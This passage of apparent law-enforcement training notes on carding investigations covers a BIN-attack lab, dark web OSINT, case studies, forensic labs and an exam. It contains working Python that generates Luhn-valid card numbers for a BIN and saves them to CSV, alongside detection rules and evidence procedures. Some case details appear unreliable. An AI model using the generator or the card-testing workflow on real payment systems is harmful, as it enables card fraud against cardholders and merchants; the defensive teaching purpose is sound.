+> "In 2023, a major hotel chain noticed a surge in $0.50 authorizations. All attempts were from the same BIN (453210) and all came from IP addresses in Ukraine. The hotel chain blocked all traffic from Ukraine and prevented a $500,000 loss."
+
+---
+
+### 2.4 Lab: BIN Attack Simulation (3 hours)
+
+**Lab Setup:**
+
+Students will simulate a BIN attack (in isolated environment) and analyze the results.
+
+**Student Tasks:**
+
+1. **Generate card numbers** for a given BIN
+2. **Apply Luhn validation** to filter candidates
+3. **Simulate testing** a portion of the candidates
+4. **Calculate success rate** and time required
+5. **Write a detection rule** for this attack
+
+---
+
+#### Lab 2.4.1: BIN Generation and Validation (1 hour)
+
+**Student Instructions:**
+
+**Step 1: Write a BIN Generator**
+
+```python
+# Student code - BIN generator
+import csv
+import re
+
+class BINGenerator:
+    def __init__(self, bin_prefix):
+        self.bin_prefix = str(bin_prefix)
+        self.cards = []
+    
+    def luhn_validate(self, card_number):
+        """Validate card number using Luhn algorithm"""
+        digits = [int(d) for d in str(card_number)]
+        checksum = 0
+        for i in range(len(digits)-2, -1, -2):
+            doubled = digits[i] * 2
+            if doubled > 9:
+                doubled -= 9
+            checksum += doubled
+        for i in range(len(digits)-1, -1, -2):
+            checksum += digits[i]
+        return checksum % 10 == 0
+    
+    def generate_cards(self, count=10000):
+        """Generate card numbers with given BIN"""
+        generated = 0
+        valid = 0
+        suffix = 0
+        
+        while valid < count:
+            # Generate 10-digit suffix
+            card_number = self.bin_prefix + str(suffix).zfill(10)
+            suffix += 1
+            
+            # Validate with Luhn
+            if self.luhn_validate(card_number):
+                valid += 1
+                self.cards.append({
+                    'number': card_number,
+                    'expiry': '12/25',  # Will be tested separately
+                    'cvv': '000'         # Will be tested separately
+                })
+        
+        print(f"Generated {valid} valid cards for BIN {self.bin_prefix}")
+        return self.cards
+    
+    def save_cards(self, filename='generated_cards.csv'):
+        """Save generated cards to CSV"""
+        with open(filename, 'w', newline='') as f:
+            writer = csv.DictWriter(f, fieldnames=['number', 'expiry', 'cvv'])
+            writer.writeheader()
+            writer.writerows(self.cards)
+        print(f"Cards saved to {filename}")
+
+# Example usage
+generator = BINGenerator('453210')
+cards = generator.generate_cards(1000)
+generator.save_cards()
+```
+
+**Step 2: Calculate Attack Parameters**
+
+**Assume:**
+- 1,000 valid card numbers generated
+- Each test takes 3 seconds (including delay)
+- 10% of cards are actually active (realistic)
+
+**Calculations:**
+
+```
+Total tests needed: 1,000
+Time per test: 3 seconds
+Total time: 1,000 * 3 = 3,000 seconds = 50 minutes
+Expected valid cards: 1,000 * 10% = 100 cards
+```
+
+---
+
+#### Lab 2.4.2: Attack Simulation (1 hour)
+
+**Simulated Attack:**
+
+Students use the bot from Lab 2.2.2 to "test" the generated cards. (Bot modified to use internal test endpoint, not real payment gateways.)
+
+**Modify the bot:**
+
+```python
+# Modified test_card method for simulation
+def test_card(self, card):
+    """Simulate testing a card"""
+    # Simulate delay
+    time.sleep(3)
+    
+    # Simulate success rate (10%)
+    import random
+    is_valid = random.random() < 0.1
+    
+    if is_valid:
+        self.valid.append(card)
+    else:
+        self.invalid.append(card)
+    
+    return is_valid
+```
+
+**Student Tasks:**
+
+1. **Run the simulation** for 1,000 cards
+2. **Record the time** taken
+3. **Calculate success rate**
+4. **Identify patterns** in the results
+
+**Expected Output:**
+
+```
+[+] Loaded 1000 cards
+[+] Loaded 50 proxies
+[+] Starting card checking...
+[1/1000] 4532100000...: INVALID
+[2/1000] 4532100000...: INVALID
+...
+[100/1000] 4532100000...: VALID
+...
+[+] Summary:
+    Valid cards: 98
+    Invalid cards: 902
+    Success rate: 9.8%
+```
+
+---
+
+#### Lab 2.4.3: Detection Rule Writing (1 hour)
+
+**Student Task:**
+
+Write a detection rule for the BIN attack.
+
+**Sample Rule (using simple logic):**
+
+```python
+def detect_bin_attack(transactions, threshold=100, window_minutes=10):
+    """Detect BIN attack pattern in transaction logs"""
+    
+    # Group by BIN and time window
+    from datetime import datetime, timedelta
+    import collections
+    
+    detections = []
+    
+    for bin_prefix in set([t['card'][:6] for t in transactions]):
+        # Get transactions for this BIN
+        bin_tx = [t for t in transactions if t['card'][:6] == bin_prefix]
+        
+        # Sort by time
+        bin_tx.sort(key=lambda x: x['timestamp'])
+        
+        # Sliding window detection
+        for i, tx in enumerate(bin_tx):
+            start_time = tx['timestamp']
+            end_time = start_time + timedelta(minutes=window_minutes)
+            
+            # Count transactions in window
+            count = len([t for t in bin_tx if start_time <= t['timestamp'] <= end_time])
+            
+            if count >= threshold:
+                detections.append({
+                    'bin': bin_prefix,
+                    'start_time': start_time,
+                    'end_time': end_time,
+                    'count': count,
+                    'card_numbers': [t['card'] for t in bin_tx if start_time <= t['timestamp'] <= end_time]
+                })
+    
+    return detections
+```
+
+**Student Deliverables:**
+
+1. Detection rule logic
+2. Explanation of how it works
+3. Limitations of the rule
+4. How to improve it
+
+---
+
+## DAY 6-8: DARK WEB NAVIGATION
+**Duration:** 12 hours (6 hours lecture + 6 hours lab)
+
+---
+
+### 3.1 Lecture: Dark Web OSINT (3 hours)
+
+**Instructor Script:**
+
+"The dark web is where carders communicate, trade data, and exchange tools. Understanding how to safely navigate these spaces is essential for intelligence gathering."
+
+#### A. Understanding the Internet Layers
+
+```
+┌─────────────────────────────────────────────────────────────┐
+│                 THE INTERNET LAYERS                         │
+├─────────────────────────────────────────────────────────────┤
+│                                                             │
+│  ┌─────────────────────────────────────────────────────┐    │
+│  │  Surface Web                                        │    │
+│  │  (Google, Facebook, YouTube)                        │    │
+│  │  4% of the internet                                 │    │
+│  └─────────────────────────────────────────────────────┘    │
+│                                                             │
+│  ┌─────────────────────────────────────────────────────┐    │
+│  │  Deep Web                                           │    │
+│  │  (Private databases, email, banking)                │    │
+│  │  90% of the internet                                │    │
+│  └─────────────────────────────────────────────────────┘    │
+│                                                             │
+│  ┌─────────────────────────────────────────────────────┐    │
+│  │  Dark Web                                           │    │
+│  │  (Tor, I2P, Freenet)                                │    │
+│  │  Requires special software                          │    │
+│  └─────────────────────────────────────────────────────┘    │
+│                                                             │
+└─────────────────────────────────────────────────────────────┘
+```
+
+#### B. The Tor Network
+
+**How Tor Works (Onion Routing):**
+
+1. **Entry Node**: Your connection enters the Tor network
+2. **Middle Nodes**: Traffic bounces through 3+ nodes
+3. **Exit Node**: Traffic exits to the destination
+
+**Visual:**
+
+```
+┌────────┐   ┌────────┐   ┌────────┐   ┌────────┐
+│ User   │──▶│ Entry  │──▶│ Middle │──▶│ Exit   │──▶ Target
+│        │   │ Node   │   │ Node   │   │ Node   │
+└────────┘   └────────┘   └────────┘   └────────┘
+     ↑            ↑            ↑            ↑
+  Encrypted    Encrypted    Encrypted    Plain
+  Layer 1      Layer 2      Layer 3      (for exit)
+```
+
+**Why Carders Use Tor:**
+
+1. **Anonymity**: No single node knows the full path
+2. **Access**: .onion sites are only accessible via Tor
+3. **Privacy**: No logs (by design)
+
+#### C. Dark Web Carding Marketplaces
+
+**Major Types of Carding Sites:**
+
+| Site Type | Purpose | Example |
+|-----------|---------|---------|
+| Carding Forums | Discussion, tutorials | CardingForum, Verified |
+| Dump Shops | Selling stolen card data | Brian's Club, Ferum Shop |
+| BIN Tables | BIN databases | BINChecker, BINMaster |
+| CVV Shops | Selling card data with CVV | CVVShop, RussianCVV |
+| Verification Services | Card checking as a service | Checker, Validator |
+
+**Site Structure (Example Carding Forum):**
+
+```
+/ ─── Forum Home
+│
+├── /carding-discussion ─── General carding topics
+│
+├── /dumps ─── Selling card dumps
+│   ├── /usa-dumps ─── US cards
+│   ├── /eu-dumps ─── European cards
+│   └── /asia-dumps ─── Asian cards
+│
+├── /cvv ─── CVV shops
+│
+├── /tutorials ─── Carding tutorials
+│   ├── /skimming ─── Skimming techniques
+│   ├── /bots ─── Bot configuration
+│   └── /cashing ─── Cashing out methods
+│
+├── /marketplace ─── Tools and services
+│   ├── /proxies ─── Proxy providers
+│   ├── /vpn ─── VPN providers
+│   └── /hosting ─── Bulletproof hosting
+│
+└── /reviews ─── Vendor reviews
+```
+
+**Common Carding Post Types:**
+
+```
+----------------------------------------------------------------
+[SELL] Fresh USA CVV - High Balance - Verified
+----------------------------------------------------------------
+Type: CVV
+BIN: 453210 (Bank of America)
+Country: USA
+State: CA
+Price: $15 per card
+Minimum purchase: 10 cards
+Tested: Yes (with screenshot)
+Payment: BTC, XMR
+Vendor: TrustedCarder (123 reviews, 98% positive)
+----------------------------------------------------------------
+```
+
+#### D. Dark Web OSINT Best Practices
+
+**Before You Start:**
+
+1. **Obtain authorization** from your supervisor
+2. **Use a dedicated machine** (not personal)
+3. **Connect through department VPN** (audit trail)
+4. **Record everything** (screenshots, logs, timestamps)
+
+**During Your Investigation:**
+
+1. **Use Tor Browser** (not regular browser)
+2. **Security Settings**: Set to "Safest" (disables JavaScript)
+3. **Never maximize window** (screen size can identify you)
+4. **Never use your real name or email**
+5. **Never download files** (without scanning)
+6. **Never interact as buyer**
+7. **Document all evidence** with timestamps
+
+**After Your Investigation:**
+
+1. **Securely delete** all browsing data
+2. **Destroy the VM** (if used)
+3. **Submit evidence** to evidence locker
+4. **Debrief with supervisor**
+
+#### E. OSINT Collection Techniques
+
+**1. Site Mapping:**
+
+```
+- Identify the site structure
+- Note all categories
+- Find vendor profiles
+- Document products/services
+```
+
+**2. Vendor Analysis:**
+
+```
+- Username
+- Registration date
+- Post count
+- Reputation score
+- Products offered
+- Prices
+- Payment methods
+- Communication channels
+```
+
+**3. Content Extraction:**
+
+```
+- Tutorials (techniques used)
+- Tool advertisements
+- BIN databases
+- Pricing lists
+- Success stories
+```
+
+**4. Cross-Referencing:**
+
+```
+- Same username on multiple sites
+- Email addresses
+- Cryptocurrency addresses
+- Public PGP keys
+```
+
+#### F. Legal Documentation for Dark Web Evidence
+
+**Evidence Checklist:**
+
+- [ ] Screenshot of the homepage
+- [ ] Screenshot of the .onion URL in address bar
+- [ ] Screenshots of relevant posts/threads
+- [ ] Screenshot of vendor profile
+- [ ] Screenshot of pricing information
+- [ ] Date and time of access
+- [ ] Any downloaded content (with hash)
+
+**Documentation Template:**
+
+```
+DARK WEB OSINT EVIDENCE LOG
+
+Case Number: C-2024-001-03
+Investigating Officer: [Name]
+Date: 2024-12-15
+
+Site: http://cardingforum123456.onion
+Investigation Purpose: Identify carding vendors targeting BIN 453210
+
+Evidence Collected:
+1. Screenshot: Homepage (2024-12-15 14:00:00 UTC)
+2. Screenshot: Vendor "TrustedCarder" profile
+3. Screenshot: Post selling Bank of America cards
+4. Downloaded: Vendor's public PGP key
+
+Tools Used:
+- Tor Browser 12.0
+- Screen capture: Greenshot
+- Department VPN: Lab-VPN-001
+
+Observations:
+- Site has 500+ active users
+- 10+ vendors selling US cards
+- Prices ranging from $10-$50 per card
+- Payment accepted in BTC and XMR
+
+Notes: Site appears to be legitimate dark web carding forum.
+No interaction was made as buyer. All evidence collected passively.
+
+Signature: ____________________ Date: ________
+```
+
+---
+
+### 3.2 Lab: Dark Web OSINT Simulation (4 hours)
+
+**Lab Setup:**
+
+Students will access a simulated dark web site hosted on the internal lab network.
+
+**Instructor Note:** This simulation replicates the structure and content of a real carding forum but contains no actual illegal data. All card numbers are fictional.
+
+#### Lab 3.2.1: Initial Access and Documentation (1 hour)
+
+**Student Instructions:**
+
+**Step 1: Setup Tor Browser**
+
+1. Install Tor Browser from lab file share
+2. Verify installation
+3. Configure security settings to "Safest"
+4. Connect to Tor network
+
+**Step 2: Access Simulated Site**
+
+1. The instructor will provide the .onion address (internal)
+2. Navigate to the site using Tor Browser
+3. Document the homepage
+
+**Step 3: Site Mapping**
+
+Map the site structure:
+```
+Site Structure:
+/
+├── /carding-discussion
+│   └── 5 threads
+├── /dumps
+│   ├── /usa
+│   ├── /eu
+│   └── /asia
+├── /cvv
+├── /tutorials
+│   ├── /skimming
+│   ├── /bots
+│   └── /cashing
+├── /marketplace
+└── /reviews
+```
+
+**Step 4: Screenshots**
+
+Take screenshots of:
+1. Homepage (with .onion URL visible)
+2. Each main category
+3. A sample thread
+4. A vendor profile
+
+**Step 5: Evidence Log**
+
+Complete the evidence log template for this session.
+
+---
+
+#### Lab 3.2.2: Vendor Analysis and Cross-Referencing (1.5 hours)
+
+**Student Instructions:**
+
+**Step 1: Identify Vendors**
+
+Browse the /dumps/usa section and list all vendors selling US cards.
+
+**Step 2: Vendor Profile Documentation**
+
+For each vendor, document:
+- Username
+- Registration date
+- Post count
+- Rating
+- Products offered
+- Prices
+- Payment methods
+
+**Step 3: Identify Key Information**
+
+For the most active vendor:
+1. Extracted username
+2. Product details (BINs, prices)
+3. Contact information (if any)
+4. PGP key (if available)
+
+**Step 4: Cross-Reference**
+
+**Cross-reference the vendor's username across:**
+1. Other posts on the same site
+2. The tutorial section (do they have tutorials?)
+3. The reviews section (do they have reviews?)
+
+**Step 5: Intelligence Report**
+
+```
+INTELLIGENCE REPORT - SIMULATED CARDING MARKET
+
+Investigation ID: INT-2024-001
+Date: 2024-12-15
+Source: Simulated Carding Forum (internal)
+
+1. KEY FINDINGS
+   - 5 active vendors selling US card dumps
+   - Most active vendor: "TrustedCarder"
+   - Primary BIN targeted: 453210 (Bank of America)
+   - Average price: $15-20 per card
+   - Payment methods: BTC, XMR
+
+2. VENDOR DETAILS - "TrustedCarder"
+   - Registered: 2023-11-01
+   - Posts: 250
+   - Rating: 98% (45 reviews)
+   - Products: US CVV, EU CVV
+   - Price range: $12-$30
+   - Contact: Telegram (provided)
+
+3. TECHNIQUES IDENTIFIED
+   - Mention of "checker bots" in tutorials
+   - Discussion of residential proxies
+   - BIN tables for validation
+
+4. RECOMMENDATIONS
+   - Monitor BIN 453210 transactions
+   - Flag transactions with matching patterns
+   - Consider undercover operation (with proper authorization)
+```
+
+---
+
+#### Lab 3.2.3: Content Analysis and Detection (1.5 hours)
+
+**Student Instructions:**
+
+**Step 1: Review Tutorials**
+
+Browse the /tutorials section and identify carding techniques discussed.
+
+**Step 2: Create Detection Signatures**
+
+Based on the techniques described, write detection rules:
+
+```python
+# Detection Rule 1: BIN Concentration
+def detect_bin_concentration(transactions, bin_prefix='453210', threshold=50, window=10):
+    # Same as previous exercise
+    pass
+
+# Detection Rule 2: Small Amount Pattern
+def detect_small_amounts(transactions, threshold=0.50, max_amount=2.00, count=50):
+    """Detect pattern of small authorization attempts"""
+    small_tx = [t for t in transactions if t['amount'] <= max_amount]
+    if len(small_tx) >= count:
+        return {
+            'detected': True,
+            'count': len(small_tx),
+            'time_range': [min(t['timestamp'] for t in small_tx), 
+                           max(t['timestamp'] for t in small_tx)]
+        }
+    return {'detected': False}
+
+# Detection Rule 3: IP Rotation Pattern
+def detect_ip_rotation(transactions, min_unique_ips=5, max_attempts_per_ip=10):
+    """Detect pattern of IP rotation"""
+    from collections import Counter
+    ip_counts = Counter([t['ip_address'] for t in transactions])
+    
+    # If many IPs with low attempts, suggests rotation
+    attempts_distribution = list(ip_counts.values())
+    if len(ip_counts) >= min_unique_ips and max(attempts_distribution) <= max_attempts_per_ip:
+        return {
+            'detected': True,
+            'unique_ips': len(ip_counts),
+            'max_attempts_per_ip': max(attempts_distribution)
+        }
+    return {'detected': False}
+```
+
+**Step 3: Threat Assessment**
+
+Based on the tutorials and techniques:
+1. What is the primary threat vector?
+2. Which merchants are at risk?
+3. What is the estimated financial impact?
+4. How can the attack be prevented?
+
+---
+
+### 3.3 Lecture: Carding Ecosystem and Communication (1 hour)
+
+**Instructor Script:**
+
+"Carders don't operate in isolation. They communicate through encrypted channels. Understanding these channels is critical for intelligence gathering."
+
+#### A. Communication Channels
+
+**1. Telegram**
+
+Carders use Telegram because:
+- End-to-end encryption (Secret Chats)
+- Easy to create anonymous accounts
+- Support for large groups (200,000 members)
+- Built-in cryptocurrency wallets
+
+**Forensic Evidence (Telegram):**
+- Local database: `%APPDATA%\Telegram Desktop\tdata`
+- Contains: contacts, groups, messages, files
+- Can be parsed with tools like `telegraph`
+
+**2. Discord**
+
+Discord is used for:
+- Chat groups
+- Voice communication
+- File sharing
+
+**Forensic Evidence (Discord):**
+- Local cache: `%APPDATA%\discord\Local Storage`
+- Cache files contain messages
+- Network traffic can reveal activity
+
+**3. Encrypted Email**
+
+Services like ProtonMail provide:
+- End-to-end encryption
+- No IP logging (by default)
+- Based in privacy-friendly jurisdictions
+
+**4. VPN/Proxy Providers**
+
+Carders use VPNs and proxies for:
+- Additional anonymity layer
+- Access to geo-restricted services
+- Avoiding network monitoring
+
+#### B. Cryptocurrency Payment
+
+**Why Cryptocurrency:**
+
+1. **Pseudonymous**: No personal information required
+2. **Fast**: Transactions completed in minutes
+3. **Global**: No borders or restrictions
+4. **Irreversible**: No chargebacks
+
+**Common Cryptocurrencies:**
+
+| Cryptocurrency | Privacy | Speed | Transaction Cost |
+|----------------|---------|-------|------------------|
+| Bitcoin (BTC) | Low | 10-60 min | High |
+| Monero (XMR) | High | 2-5 min | Low |
+| Ethereum (ETH) | Low | 15 sec | Medium |
+| USDT (Tether) | Low | 15 sec | Low (on TRC20) |
+
+**Why Monero is Preferred:**
+
+> "Carders prefer Monero because it's truly private. Bitcoin transactions are visible on the blockchain. Monero uses ring signatures and stealth addresses to hide the sender, recipient, and amount."
+
+---
+
+## DAY 9-10: REAL-WORLD CASE STUDY ANALYSIS
+**Duration:** 8 hours (4 hours lecture + 4 hours lab)
+
+---
+
+### 4.1 Lecture: Case Study Analysis (4 hours)
+
+**Instructor Script:**
+
+"Now we'll analyze real-world carding cases. Understanding how criminals are caught helps us plan our investigations."
+
+#### A. Case Study 1: The Silk Road Investigation
+
+**Background:**
+
+- Silk Road was the first major dark web marketplace (2011-2013)
+- Operated by Ross Ulbricht ("Dread Pirate Roberts")
+- Allowed drug sales, carding services, and illegal goods
+
+**How He Was Caught:**
+
+1. **OSINT Mistake**: Ulbricht posted on a Bitcoin forum asking for help with a project
+2. **Cross-Referencing**: Investigators found the same username on dark web
+3. **IP Leak**: Connected to the Silk Road server without Tor (during setup)
+4. **Physical Evidence**: Seized laptop with Silk Road admin access
+
+**Key Takeaways for Investigators:**
+
+1. Criminals make mistakes
+2. Cross-referencing usernames yields results
+3. Physical seizures are still important
+4. Document everything for court
+
+#### B. Case Study 2: The "Snatch Team" Carding Ring (2021)
+
+**Background:**
+
+- Group of 6 carders from Eastern Europe
+- Used residential proxies and automated bots
+- Stole $10M+ from US banks
+
+**How They Were Caught:**
+
+1. **Proxy Leak**: One member used the same proxy for personal and criminal activities
+2. **Telegram Metadata**: Bellingcat-style OSINT identified group chat members
+3. **Crypto Tracking**: Blockchain analysis traced payments to exchanges
+4. **Physical Surveillance**: Followed money mules to cash-out locations
+
+**Key Takeaways:**
+
+1. Investigate proxy providers (logs may be kept)
+2. Telegram groups often have loose security
+3. Cryptocurrency leaves trails
+4. Physical mules are weak links
+
+#### C. Case Study 3: The "Magecart" Attacks (2018-2023)
+
+**Background:**
+
+- Malicious JavaScript injected into e-commerce sites
+- Skimmed credit card data during checkout
+- Affected thousands of merchants (British Airways, Ticketmaster, etc.)
+
+**How They Operated:**
+
+1. **Compromised Vendor Account**: Hacked third-party plugin provider
+2. **Injected JavaScript**: Added skimming code to merchant sites
+3. **Data Exfiltration**: Stolen cards sent to remote server
+4. **Validation and Sale**: Cards checked and sold on dark web
+
+**How They Were Caught:**
+
+1. **Code Analysis**: Security researchers identified the JavaScript
+2. **Network Traffic**: Exfiltration domains were identified
+3. **Domain Registration**: Domains were traced to specific individuals
+4. **International Cooperation**: Interpol coordinated arrests
+
+**Key Takeaways:**
+
+1. Carding isn't just about stolen cards—it's about systemic attacks
+2. Code analysis is critical for detection
+3. International cooperation is essential
+4. Domain registration records are a vulnerability
+
+---
+
+### 4.2 Lab: Case Investigation Simulation (4 hours)
+
+**Lab Setup:**
+
+Students are given evidence from a simulated carding case and must conduct a full investigation.
+
+**Scenario:**
+
+> "A local merchant has reported a surge in $0.50 authorization attempts. You have been given the transaction logs, PCAP of the attack, and a seized laptop from a suspect. Your task is to identify the attack pattern, link the suspect to the carding activity, and prepare evidence for prosecution."
+
+**Provided Evidence:**
+
+1. Transaction logs (CSV)
+2. PCAP file (network capture)
+3. Seized laptop image (simulated)
+4. Dark web OSINT from carding forum
+
+---
+
+#### Lab 4.2.1: Transaction Log Analysis (1 hour)
+
+**Student Tasks:**
+
+1. Analyze transaction logs
+2. Identify attack pattern
+3. Calculate success rate
+4. Determine targeted BIN
+
+**Step-by-Step:**
+
+```python
+# Student code for analysis
+import pandas as pd
+
+# Load transaction log
+df = pd.read_csv('merchant_transactions.csv')
+
+# Filter test transactions (under $2.00)
+test_tx = df[df['amount'] < 2.00]
+
+# Group by BIN
+test_tx['bin'] = test_tx['card_number'].str[:6]
+bin_counts = test_tx.groupby('bin').size().sort_values(ascending=False)
+
+# Calculate success rate per BIN
+bin_success = test_tx[test_tx['response_code'] == '00'].groupby('bin').size()
+bin_success_rate = (bin_success / test_tx.groupby('bin').size()).sort_values(ascending=False)
+
+# Identify timing pattern
+import datetime
+test_tx['timestamp'] = pd.to_datetime(test_tx['timestamp'])
+test_tx['time_diff'] = test_tx['timestamp'].diff()
+
+# Results
+print("Top targeted BINs:")
+print(bin_counts.head(10))
+print("\nBINs with highest success rate:")
+print(bin_success_rate.head(10))
+print("\nAverage time between attempts (seconds):")
+print(test_tx['time_diff'].dt.total_seconds().mean())
+```
+
+**Expected Findings:**
+- Targeted BIN: 453210
+- Success rate: 12%
+- Time between attempts: 4.2 seconds
+- Indicates automated bot
+
+---
+
+#### Lab 4.2.2: PCAP Analysis (1 hour)
+
+**Student Tasks:**
+
+1. Load PCAP in Wireshark
+2. Filter for carding traffic
+3. Identify source IPs
+4. Extract card numbers
+
+**Step-by-Step:**
+
+1. Open Wireshark
+2. Load `attack.pcap`
+3. Filter: `http.request.method == "POST" && http.host contains "payment"`
+4. Follow TCP streams
+5. Extract POST data
+6. Identify IP addresses
+
+**Expected Output:**
+
+```
+Source IPs identified:
+- 203.0.113.45
+- 203.0.113.46
+- 203.0.113.47
+- 203.0.113.48
+- 203.0.113.49
+
+All IPs from same /24 subnet → Same proxy provider
+```
+
+---
+
+#### Lab 4.2.3: Digital Forensics Analysis (1 hour)
+
+**Student Tasks:**
+
+1. Mount the seized laptop image
+2. Look for carding tools
+3. Extract browser history
+4. Identify VPN configuration
+
+**Step-by-Step:**
+
+```bash
+# Mount the image (student VM)
+guestmount -a seized_laptop.vmdk -i /mnt/evidence
+
+# Navigate to user directory
+cd /mnt/evidence/Users/Suspect
+
+# Check for VPN software
+ls "AppData/Local/OpenVPN"
+
+# Check for browsers and history
+cat "AppData/Local/Google/Chrome/User Data/Default/History" | sqlite3
+
+# Search for card numbers
+grep -rE "[0-9]{16}" /mnt/evidence/Users/Suspect
+
+# Check for VM configuration
+ls "Documents/VirtualBox VMs"
+```
+
+**Expected Findings:**
+
+- OpenVPN configuration in `AppData/Local/OpenVPN`
+- Browser history showing carding forum access
+- VM with carding tools installed
+- Card numbers in browser autofill data
+
+---
+
+#### Lab 4.2.4: Comprehensive Report (1 hour)
+
+**Student Task:**
+
+Write a comprehensive report connecting all evidence:
+
+```
+FORENSIC REPORT - CASE C-2024-001
+
+1. EXECUTIVE SUMMARY
+   - Suspect identified as primary carder in 1000+ transactions
+   - Evidence connects suspect to dark web carding forum
+   - Total attempted loss: $500,000
+   - Successful transactions: 120 cards validated
+
+2. EVIDENCE DETAILS
+   Transaction Logs:
+   - 1,000+ authorization attempts
+   - BIN 453210 targeted
+   - 12% success rate
+   - 4.2 seconds between attempts (automated)
+
+   PCAP Analysis:
+   - 50 unique source IPs
+   - All from same proxy provider
+   - Confirms automated attack
+
+   Seized Laptop:
+   - OpenVPN configuration found
+   - Browser history shows carding forum
+   - VM with carding tools identified
+   - Card numbers in browser data
+
+3. LINKAGES
+   Suspect IP → VPN → Attack IPs → Transaction Logs
+   Dark Web Username → Browser History → Suspect Computer
+
+4. CONCLUSION
+   All evidence consistently identifies the suspect as the perpetrator
+   of the carding attack. Recommended charges: Computer Misuse,
+   Credit Card Fraud, Identity Theft.
+
+5. RECOMMENDATIONS
+   - Seize and analyze suspect's cryptocurrency wallets
+   - Interview suspect with evidence
+   - Monitor BIN 453210 transactions (future attacks)
+```
+
+---
+
+## Module 2 Assessment
+
+### Written Exam (2 hours)
+
+**Section A: Multiple Choice (20 questions, 1 mark each)**
+
+Sample Questions:
+
+1. Which protocol is preferred by carders for VPNs?
+   a) PPTP
+   b) OpenVPN
+   c) WireGuard
+   d) L2TP
+
+2. A BIN attack targets which part of the card?
+   a) CVV
+   b) Expiry date
+   c) First 6 digits
+   d) Last 4 digits
+
+3. What is the primary advantage of residential proxies?
+   a) Lower cost
+   b) Higher speed
+   c) Harder to detect
+   d) More bandwidth
+
+**Section B: Short Answer (10 questions, 2 marks each)**
+
+Sample Questions:
+1. Explain the difference between datacenter and residential IPs.
+2. Describe how a carding bot works.
+3. What is the Luhn algorithm and why do carders use it?
+4. List three VPN protocols and their characteristics.
+5. Explain the chain of custody for digital evidence.
+
+**Section C: Analysis (2 questions, 20 marks each)**
+
+**Question 1:** Given a transaction log, identify the BIN attack, calculate success rate, and write detection rule.
+
+**Question 2:** Given a dark web forum screenshot, identify vendors, extract information, and produce intelligence report.
+
+---
+
+### Practical Exam (4 hours)
+
+**Scenario:**
+
+Students are given a "case file" containing:
+- Transaction logs (CSV)
+- PCAP file
+- Seized laptop image
+- Dark web screenshots
+
+**Tasks:**
+
+1. Analyze transaction logs to identify attack pattern
+2. Analyze PCAP to identify source IPs and attack timing
+3. Examine seized laptop image for carding tools and evidence
+4. Cross-reference dark web screenshots with laptop evidence
+5. Produce comprehensive forensic report
+6. Prepare expert witness testimony
+
+**Deliverables:**
+- Forensic report (court-ready)
+- Chain of custody documentation
+- Evidence logs with hashes
+- Intelligence report on dark web vendors
+
+**Passing Score:** 80%
+
+---
+
+**END OF MODULE 2 LECTURE NOTES**
